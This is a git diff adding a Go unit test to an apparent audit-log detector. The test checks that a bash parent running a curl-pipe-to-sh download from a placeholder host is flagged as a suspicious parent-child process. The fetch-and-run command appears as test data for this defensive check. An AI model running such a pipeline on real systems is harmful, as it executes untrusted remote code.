@@ -84,3 +84,17 @@ func TestAuditExecveDoesNotFlagOrdinaryCurlDownload(t *testing.T) {
 		t.Fatal("ordinary curl download must not trigger the shell-download rule")
 	}
 }
+
+func TestAuditExecveDetectsPipeInParentCommandLine(t *testing.T) {
+	now := time.Date(2026, 12, 25, 10, 0, 0, 0, time.UTC)
+	events := []model.Event{
+		{Timestamp: now, Host: "linux-host", EventID: "audit:29", Raw: map[string]any{"audit_record_types": []string{"EXECVE"}, "pid": "100", "ppid": "1", "exe": "/bin/bash", "command_line": "bash -c pipeline"}},
+		{Timestamp: now.Add(time.Second), Host: "linux-host", EventID: "audit:30", Raw: map[string]any{
+			"audit_record_types": []string{"EXECVE"}, "pid": "200", "ppid": "100", "exe": "/usr/bin/curl",
+			"command_line": "curl https://example.invalid/payload", "parent_command_line": "bash -c 'curl https://example.invalid/payload | sh'",
+		}},
+	}
+	if !hasRule(Analyze(events), "process.suspicious-parent-child") {
+		t.Fatal("expected parent shell pipeline to be recognized")
+	}
+}
